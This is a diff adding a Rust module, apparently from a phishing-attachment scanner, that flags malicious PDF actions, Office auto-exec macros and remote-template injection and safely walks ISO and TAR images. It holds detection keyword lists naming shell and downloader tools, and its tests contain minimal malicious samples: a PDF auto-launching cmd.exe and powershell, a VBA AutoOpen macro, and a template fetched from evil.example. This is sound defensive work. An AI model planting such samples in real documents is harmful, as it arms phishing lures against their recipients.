@@ -1,0 +1,588 @@
+// SPDX-License-Identifier: MPL-2.0
+
+//! Pure-Rust, zero-`unsafe`, strictly bounded static analyzers for common
+//! phishing attachment formats (`s8guard-core`):
+//! - **PDF (`%PDF-`)**: detects high-confidence `/OpenAction` + `/Launch` or
+//!   obfuscated `/JavaScript` execution payloads.
+//! - **Office OLE2 & OOXML macros / remote templates**: inspects legacy OLE2
+//!   documents, OOXML `vbaProject.bin`, and `*.xml.rels` external template
+//!   injection (e.g. `ms-msdt:` / remote `attachedTemplate`).
+//! - **ISO 9660 (`.iso`)**: zero-copy, cycle-safe pure-Rust in-memory volume
+//!   reader that extracts embedded `.lnk`/`.exe`/`.vbs`/`.hta` lures without
+//!   mounting the image.
+//! - **TAR (`ustar`)**: strictly bounded in-memory TAR extractor with anti-slip
+//!   entry validation.
+
+use std::collections::HashSet;
+use std::io::{Cursor, Read};
+
+use s8guard_types::{DetectionSource, S8Error, ScanVerdict, ThreatSeverity};
+
+use crate::unpacker::{validate_entry_name, ArchiveLimits, ArchiveTraversalAction};
+
+/// Legacy OLE2 Compound Binary File magic bytes (`.doc`, `.xls`, `.ppt`, `vbaProject.bin`).
+pub const OLE2_MAGIC: [u8; 8] = [0xD0, 0xCF, 0x11, 0xE0, 0xA1, 0xB1, 0x1A, 0xE1];
+
+/// Standard ISO 9660 logical block size in bytes.
+const ISO_SECTOR_SIZE: usize = 2048;
+
+/// Offset of the Primary Volume Descriptor (`sector 16`).
+const ISO_PVD_OFFSET: usize = 16 * ISO_SECTOR_SIZE;
+
+/// Maximum byte size inspected by the PDF/OLE2 static heuristic scanners (20 MiB).
+const MAX_DOC_INSPECT_BYTES: usize = 20 * 1024 * 1024;
+
+/// Maximum directory entries traversed inside an ISO 9660 image.
+const MAX_ISO_ENTRIES: usize = 256;
+
+/// Returns `true` if `bytes` begins with the PDF header (`%PDF-`).
+#[must_use]
+pub fn is_pdf_magic(bytes: &[u8]) -> bool {
+    bytes.len() >= 5 && bytes.starts_with(b"%PDF-")
+}
+
+/// Returns `true` if `bytes` begins with the OLE2 Compound Binary magic header.
+#[must_use]
+pub fn is_ole2_magic(bytes: &[u8]) -> bool {
+    bytes.len() >= OLE2_MAGIC.len() && bytes.starts_with(&OLE2_MAGIC)
+}
+
+/// Returns `true` if `bytes` contains an ISO 9660 Primary Volume Descriptor (`CD001` at `0x8001`).
+#[must_use]
+pub fn is_iso9660_magic(bytes: &[u8]) -> bool {
+    bytes
+        .get(ISO_PVD_OFFSET + 1..ISO_PVD_OFFSET + 6)
+        .is_some_and(|sig| sig == b"CD001")
+}
+
+/// Returns `true` if `bytes` looks like a POSIX `ustar` TAR archive (`ustar` at offset 257).
+#[must_use]
+pub fn is_tar_magic(bytes: &[u8]) -> bool {
+    bytes.len() >= 512 && bytes.get(257..262).is_some_and(|magic| magic == b"ustar")
+}
+
+/// Static heuristic check for high-confidence malicious PDF actions (`/OpenAction` +
+/// `/Launch` or dangerous `/JavaScript` sinks).
+#[must_use]
+pub fn inspect_pdf_bytes(bytes: &[u8]) -> Option<ScanVerdict> {
+    if !is_pdf_magic(bytes) || bytes.len() > MAX_DOC_INSPECT_BYTES {
+        return None;
+    }
+
+    let has_auto = contains_ascii_ci(bytes, b"/openaction") || contains_ascii_ci(bytes, b"/aa");
+    if !has_auto {
+        return None;
+    }
+
+    // 1. Auto-triggered OS command launch (`/OpenAction` + `/Launch`).
+    if contains_ascii_ci(bytes, b"/launch")
+        && (contains_ascii_ci(bytes, b"cmd.exe")
+            || contains_ascii_ci(bytes, b"powershell")
+            || contains_ascii_ci(bytes, b"mshta")
+            || contains_ascii_ci(bytes, b"wscript")
+            || contains_ascii_ci(bytes, b"/win"))
+    {
+        return Some(ScanVerdict::Malicious {
+            threat_name: "Phish.PDF.AutoLaunchAction".to_string(),
+            severity: ThreatSeverity::High,
+            source: DetectionSource::Heuristic {
+                score: 90,
+                reasons: vec!["PDF combines /OpenAction with /Launch command execution".to_string()],
+            },
+        });
+    }
+
+    // 2. Auto-triggered JavaScript with active exploit/dropper APIs.
+    let has_js = contains_ascii_ci(bytes, b"/javascript") || contains_ascii_ci(bytes, b"/js");
+    if has_js
+        && (contains_ascii_ci(bytes, b"exportdataobject")
+            || contains_ascii_ci(bytes, b"app.launchurl")
+            || (contains_ascii_ci(bytes, b"eval(") && contains_ascii_ci(bytes, b"unescape(")))
+    {
+        return Some(ScanVerdict::Malicious {
+            threat_name: "Phish.PDF.AutoExecJavaScript".to_string(),
+            severity: ThreatSeverity::High,
+            source: DetectionSource::Heuristic {
+                score: 85,
+                reasons: vec![
+                    "PDF combines /OpenAction with active /JavaScript payload execution"
+                        .to_string(),
+                ],
+            },
+        });
+    }
+
+    None
+}
+
+/// Static heuristic check for OLE2 Office documents or extracted `vbaProject.bin`
+/// streams combining auto-exec VBA macros with shell/download execution APIs.
+#[must_use]
+pub fn inspect_ole2_macro_bytes(bytes: &[u8]) -> Option<ScanVerdict> {
+    if !is_ole2_magic(bytes) || bytes.len() > MAX_DOC_INSPECT_BYTES {
+        return None;
+    }
+
+    let has_vba = contains_ascii_ci(bytes, b"_vba_project")
+        || contains_ascii_ci(bytes, b"vba_project_cur")
+        || contains_ascii_ci(bytes, b"attribut vb_name")
+        || contains_ascii_ci(bytes, b"attribute vb_name");
+    if !has_vba {
+        return None;
+    }
+
+    let has_auto = contains_ascii_ci(bytes, b"autoopen")
+        || contains_ascii_ci(bytes, b"auto_open")
+        || contains_ascii_ci(bytes, b"autoexec")
+        || contains_ascii_ci(bytes, b"document_open")
+        || contains_ascii_ci(bytes, b"workbook_open");
+    if !has_auto {
+        return None;
+    }
+
+    let exec_indicators: &[&[u8]] = &[
+        b"wscript.shell",
+        b"powershell",
+        b"urldownloadtofile",
+        b"msxml2.xmlhttp",
+        b"adodb.stream",
+        b"cmd.exe",
+        b"createobject(\"shell",
+    ];
+    let hit_count = exec_indicators
+        .iter()
+        .filter(|pat| contains_ascii_ci(bytes, pat))
+        .count();
+
+    if hit_count >= 1 {
+        return Some(ScanVerdict::Malicious {
+            threat_name: "Macro.Office.SuspiciousAutoExec".to_string(),
+            severity: ThreatSeverity::High,
+            source: DetectionSource::Heuristic {
+                score: 88,
+                reasons: vec![
+                    "Office OLE2/VBA macro combines auto-execution trigger with shell or downloader API"
+                        .to_string(),
+                ],
+            },
+        });
+    }
+
+    None
+}
+
+/// Inspects an individual unpacked OOXML member (e.g. `word/vbaProject.bin` or
+/// `word/_rels/document.xml.rels`) for macro payloads and remote template injection.
+#[must_use]
+pub fn inspect_ooxml_member(member_path: &str, bytes: &[u8]) -> Option<ScanVerdict> {
+    let lower = member_path.to_ascii_lowercase();
+
+    if lower.ends_with("vbaproject.bin") {
+        return inspect_ole2_macro_bytes(bytes);
+    }
+
+    if lower.ends_with(".rels") && bytes.len() <= 512 * 1024 {
+        let has_external = contains_ascii_ci(bytes, b"targetmode=\"external\"");
+        if has_external {
+            // Follina (`ms-msdt:`) or external remote template / OLE object loading over HTTP/SMB.
+            let is_msdt = contains_ascii_ci(bytes, b"ms-msdt:");
+            let is_template_or_ole = contains_ascii_ci(bytes, b"attachedtemplate")
+                || contains_ascii_ci(bytes, b"oleobject")
+                || contains_ascii_ci(bytes, b"/frame");
+            let has_remote_target = contains_ascii_ci(bytes, b"target=\"http://")
+                || contains_ascii_ci(bytes, b"target=\"https://")
+                || contains_ascii_ci(bytes, b"target=\"file://")
+                || contains_ascii_ci(bytes, b"target=\"\\\\");
+
+            if is_msdt || (is_template_or_ole && has_remote_target) {
+                return Some(ScanVerdict::Malicious {
+                    threat_name: "Phish.Office.ExternalTemplateInjection".to_string(),
+                    severity: ThreatSeverity::High,
+                    source: DetectionSource::Heuristic {
+                        score: 90,
+                        reasons: vec![format!(
+                            "OOXML relationship ({member_path}) loads external remote template or protocol handler"
+                        )],
+                    },
+                });
+            }
+        }
+    }
+
+    None
+}
+
+/// Zero-copy, bounded ISO 9660 image inspector invoking `on_member(display_path, slice)`
+/// for every embedded regular file (capped by `limits`).
+pub fn inspect_iso9660_bytes<F>(
+    bytes: &[u8],
+    container_label: &str,
+    limits: &ArchiveLimits,
+    mut on_member: F,
+) -> Result<(), S8Error>
+where
+    F: FnMut(&str, &[u8]) -> Result<ArchiveTraversalAction, S8Error>,
+{
+    if !is_iso9660_magic(bytes) {
+        return Ok(());
+    }
+    let root_record = match bytes.get(ISO_PVD_OFFSET + 156..ISO_PVD_OFFSET + 190) {
+        Some(slice) => slice,
+        None => return Ok(()),
+    };
+    let root_lba = read_u32_le(root_record, 2).unwrap_or(0) as usize;
+    let root_len = read_u32_le(root_record, 10).unwrap_or(0) as usize;
+    if root_lba == 0 || root_len == 0 {
+        return Ok(());
+    }
+
+    let max_entries = limits.max_entries.min(MAX_ISO_ENTRIES);
+    let mut visited_dirs: HashSet<(usize, usize)> = HashSet::new();
+    let mut stack: Vec<(usize, usize, usize, String)> =
+        vec![(root_lba, root_len, 1, String::new())];
+    let mut seen_entries: usize = 0;
+    let mut total_bytes: u64 = 0;
+
+    while let Some((dir_lba, dir_len, depth, prefix)) = stack.pop() {
+        if depth > limits.max_depth as usize {
+            continue;
+        }
+        if !visited_dirs.insert((dir_lba, dir_len)) {
+            continue;
+        }
+        let Some(dir_start) = dir_lba.checked_mul(ISO_SECTOR_SIZE) else {
+            continue;
+        };
+        let capped_dir_len = dir_len.min(2 * 1024 * 1024);
+        let Some(dir_end) = dir_start.checked_add(capped_dir_len) else {
+            continue;
+        };
+        let Some(dir_bytes) = bytes.get(dir_start..dir_end) else {
+            continue;
+        };
+
+        let mut offset = 0usize;
+        while offset < dir_bytes.len() {
+            let rec_len = usize::from(dir_bytes[offset]);
+            if rec_len == 0 {
+                // Advance to the next 2048-byte sector boundary.
+                let next_sector = ((offset / ISO_SECTOR_SIZE) + 1) * ISO_SECTOR_SIZE;
+                if next_sector <= offset || next_sector >= dir_bytes.len() {
+                    break;
+                }
+                offset = next_sector;
+                continue;
+            }
+            if rec_len < 34 || offset + rec_len > dir_bytes.len() {
+                break;
+            }
+            let rec = &dir_bytes[offset..offset + rec_len];
+            offset += rec_len;
+
+            let flags = rec[25];
+            let name_len = usize::from(rec[32]);
+            if 33 + name_len > rec.len() {
+                continue;
+            }
+            let raw_name = &rec[33..33 + name_len];
+            // Skip `.` (0x00) and `..` (0x01) directory self/parent records.
+            if raw_name == [0x00] || raw_name == [0x01] {
+                continue;
+            }
+            let raw_str = String::from_utf8_lossy(raw_name);
+            let clean_name = raw_str
+                .split(';')
+                .next()
+                .unwrap_or(&raw_str)
+                .trim_end_matches('.')
+                .to_string();
+            if clean_name.is_empty() {
+                continue;
+            }
+
+            let entry_lba = read_u32_le(rec, 2).unwrap_or(0) as usize;
+            let entry_len = read_u32_le(rec, 10).unwrap_or(0) as usize;
+            let rel_path = if prefix.is_empty() {
+                clean_name
+            } else {
+                format!("{prefix}/{clean_name}")
+            };
+
+            let is_dir = (flags & 0x02) != 0;
+            if is_dir {
+                if depth < limits.max_depth as usize {
+                    stack.push((entry_lba, entry_len, depth + 1, rel_path));
+                }
+                continue;
+            }
+
+            seen_entries += 1;
+            if seen_entries > max_entries {
+                break;
+            }
+            if entry_len as u64 > limits.max_single_entry_bytes {
+                continue;
+            }
+            total_bytes = total_bytes.saturating_add(entry_len as u64);
+            if total_bytes > limits.max_total_extract_bytes {
+                return Err(S8Error::ArchiveBombDetected {
+                    reason: format!(
+                        "ISO image {container_label} exceeded total extraction limit ({} bytes)",
+                        limits.max_total_extract_bytes
+                    ),
+                });
+            }
+
+            let Some(file_start) = entry_lba.checked_mul(ISO_SECTOR_SIZE) else {
+                continue;
+            };
+            let Some(file_end) = file_start.checked_add(entry_len) else {
+                continue;
+            };
+            let Some(file_slice) = bytes.get(file_start..file_end) else {
+                continue;
+            };
+
+            let breadcrumb = format!("{container_label}!{rel_path}");
+            if matches!(
+                on_member(&breadcrumb, file_slice)?,
+                ArchiveTraversalAction::Stop
+            ) {
+                return Ok(());
+            }
+        }
+    }
+
+    Ok(())
+}
+
+/// Strictly bounded POSIX TAR in-memory archive inspector with anti-path-slip
+/// validation and total extracted-byte enforcement.
+pub fn inspect_tar_bytes<F>(
+    bytes: &[u8],
+    container_label: &str,
+    limits: &ArchiveLimits,
+    mut on_member: F,
+) -> Result<(), S8Error>
+where
+    F: FnMut(&str, &[u8]) -> Result<ArchiveTraversalAction, S8Error>,
+{
+    if !is_tar_magic(bytes) {
+        return Ok(());
+    }
+    let mut archive = tar::Archive::new(Cursor::new(bytes));
+    let entries = match archive.entries() {
+        Ok(e) => e,
+        Err(_) => return Ok(()),
+    };
+
+    let mut count = 0usize;
+    let mut total_extracted: u64 = 0;
+
+    for entry_res in entries {
+        let mut entry = match entry_res {
+            Ok(e) => e,
+            Err(_) => break,
+        };
+        if !entry.header().entry_type().is_file() {
+            continue;
+        }
+        count += 1;
+        if count > limits.max_entries {
+            return Err(S8Error::ArchiveBombDetected {
+                reason: format!(
+                    "TAR archive {container_label} exceeded max entry count ({})",
+                    limits.max_entries
+                ),
+            });
+        }
+        let raw_name = entry
+            .path()
+            .map(|p| p.to_string_lossy().into_owned())
+            .unwrap_or_default();
+        validate_entry_name(&raw_name, container_label)?;
+        let declared = entry.size();
+        if declared > limits.max_single_entry_bytes {
+            continue;
+        }
+        if total_extracted.saturating_add(declared) > limits.max_total_extract_bytes {
+            return Err(S8Error::ArchiveBombDetected {
+                reason: format!(
+                    "TAR archive {container_label} exceeded total extraction limit ({} bytes)",
+                    limits.max_total_extract_bytes
+                ),
+            });
+        }
+
+        let mut buf = Vec::new();
+        let read_cap = limits.max_single_entry_bytes.saturating_add(1);
+        let mut limited = (&mut entry).take(read_cap);
+        if limited.read_to_end(&mut buf).is_err() {
+            continue;
+        }
+        if buf.len() as u64 > limits.max_single_entry_bytes {
+            continue;
+        }
+        total_extracted = total_extracted.saturating_add(buf.len() as u64);
+        if total_extracted > limits.max_total_extract_bytes {
+            return Err(S8Error::ArchiveBombDetected {
+                reason: format!(
+                    "TAR archive {container_label} exceeded total extraction limit ({} bytes)",
+                    limits.max_total_extract_bytes
+                ),
+            });
+        }
+
+        let breadcrumb = format!("{container_label}!{raw_name}");
+        if matches!(on_member(&breadcrumb, &buf)?, ArchiveTraversalAction::Stop) {
+            return Ok(());
+        }
+    }
+
+    Ok(())
+}
+
+fn read_u32_le(buf: &[u8], offset: usize) -> Option<u32> {
+    let slice = buf.get(offset..offset + 4)?;
+    Some(u32::from_le_bytes([slice[0], slice[1], slice[2], slice[3]]))
+}
+
+/// Zero-allocation case-insensitive ASCII substring search over raw byte buffers.
+fn contains_ascii_ci(haystack: &[u8], needle_lower: &[u8]) -> bool {
+    if needle_lower.is_empty() || haystack.len() < needle_lower.len() {
+        return false;
+    }
+    haystack.windows(needle_lower.len()).any(|win| {
+        win.iter()
+            .zip(needle_lower.iter())
+            .all(|(&a, &b)| a.to_ascii_lowercase() == b)
+    })
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    fn build_minimal_iso(filename: &str, payload: &[u8]) -> Vec<u8> {
+        // Sectors: 0..16 zero, 16 PVD, 17 root dir, 18 file data
+        let mut img = vec![0u8; 20 * ISO_SECTOR_SIZE];
+
+        // Primary Volume Descriptor at sector 16
+        let pvd = ISO_PVD_OFFSET;
+        img[pvd] = 1;
+        img[pvd + 1..pvd + 6].copy_from_slice(b"CD001");
+        img[pvd + 6] = 1;
+
+        // Root directory record at PVD + 156 pointing to sector 17
+        let root_rec = pvd + 156;
+        img[root_rec] = 34;
+        img[root_rec + 2..root_rec + 6].copy_from_slice(&17u32.to_le_bytes());
+        img[root_rec + 10..root_rec + 14].copy_from_slice(&(ISO_SECTOR_SIZE as u32).to_le_bytes());
+        img[root_rec + 25] = 0x02; // directory
+        img[root_rec + 32] = 1;
+        img[root_rec + 33] = 0;
+
+        // File directory entry at sector 17 pointing to sector 18
+        let dir = 17 * ISO_SECTOR_SIZE;
+        let name_bytes = filename.as_bytes();
+        let rec_len = 33 + name_bytes.len() + usize::from(name_bytes.len().is_multiple_of(2));
+        img[dir] = rec_len as u8;
+        img[dir + 2..dir + 6].copy_from_slice(&18u32.to_le_bytes());
+        img[dir + 10..dir + 14].copy_from_slice(&(payload.len() as u32).to_le_bytes());
+        img[dir + 25] = 0x00; // regular file
+        img[dir + 32] = name_bytes.len() as u8;
+        img[dir + 33..dir + 33 + name_bytes.len()].copy_from_slice(name_bytes);
+
+        // File payload at sector 18
+        let data = 18 * ISO_SECTOR_SIZE;
+        img[data..data + payload.len()].copy_from_slice(payload);
+        img
+    }
+
+    #[test]
+    fn pdf_analyzer_catches_auto_launch_and_ignores_benign_pdf() {
+        let benign = b"%PDF-1.7\n1 0 obj<< /Type /Catalog /Pages 2 0 R >>endobj\n%%EOF";
+        assert!(inspect_pdf_bytes(benign).is_none());
+
+        let malicious = b"%PDF-1.7\n<< /OpenAction << /S /Launch /Win << /F (cmd.exe) /P (/c powershell) >> >> >>";
+        let verdict = inspect_pdf_bytes(malicious).expect("malicious PDF detected");
+        assert!(matches!(verdict, ScanVerdict::Malicious { .. }));
+    }
+
+    #[test]
+    fn ole2_and_ooxml_analyzers_catch_autoexec_macro_and_remote_template() {
+        let mut benign_ole = OLE2_MAGIC.to_vec();
+        benign_ole.extend_from_slice(b"Quarterly Budget Report 2026");
+        assert!(inspect_ole2_macro_bytes(&benign_ole).is_none());
+
+        let mut mal_ole = OLE2_MAGIC.to_vec();
+        mal_ole.extend_from_slice(b"_VBA_PROJECT\0Sub AutoOpen()\nCreateObject(\"WScript.Shell\").Run \"powershell\"\nEnd Sub");
+        assert!(matches!(
+            inspect_ole2_macro_bytes(&mal_ole),
+            Some(ScanVerdict::Malicious { .. })
+        ));
+
+        let rels = br#"<Relationships><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="https://evil.example/payload.dotm" TargetMode="External"/></Relationships>"#;
+        assert!(matches!(
+            inspect_ooxml_member("word/_rels/document.xml.rels", rels),
+            Some(ScanVerdict::Malicious { .. })
+        ));
+    }
+
+    #[test]
+    fn iso9660_extractor_reads_embedded_lure_file_zero_copy() {
+        let payload = b"INVOICE_LURE_PAYLOAD_12345";
+        let iso = build_minimal_iso("INVOICE.LNK;1", payload);
+        assert!(is_iso9660_magic(&iso));
+
+        let mut extracted: Vec<(String, Vec<u8>)> = Vec::new();
+        inspect_iso9660_bytes(
+            &iso,
+            "invoice.iso",
+            &ArchiveLimits::default(),
+            |name, data| {
+                extracted.push((name.to_string(), data.to_vec()));
+                Ok(ArchiveTraversalAction::Continue)
+            },
+        )
+        .expect("iso inspect");
+
+        assert_eq!(extracted.len(), 1);
+        assert_eq!(extracted[0].0, "invoice.iso!INVOICE.LNK");
+        assert_eq!(extracted[0].1, payload);
+    }
+
+    #[test]
+    fn tar_extractor_inspects_regular_files_cleanly() {
+        let mut tar_buf = Vec::new();
+        {
+            let mut builder = tar::Builder::new(&mut tar_buf);
+            let data = b"hello tar payload";
+            let mut header = tar::Header::new_gnu();
+            header.set_size(data.len() as u64);
+            header.set_mode(0o644);
+            header.set_cksum();
+            builder
+                .append_data(&mut header, "nested/sample.txt", &data[..])
+                .expect("append");
+            builder.finish().expect("finish");
+        }
+        assert!(is_tar_magic(&tar_buf));
+
+        let mut seen = Vec::new();
+        inspect_tar_bytes(
+            &tar_buf,
+            "pkg.tar",
+            &ArchiveLimits::default(),
+            |name, data| {
+                seen.push((name.to_string(), data.to_vec()));
+                Ok(ArchiveTraversalAction::Continue)
+            },
+        )
+        .expect("tar inspect");
+
+        assert_eq!(seen.len(), 1);
+        assert_eq!(seen[0].0, "pkg.tar!nested/sample.txt");
+        assert_eq!(seen[0].1, b"hello tar payload");
+    }
+}
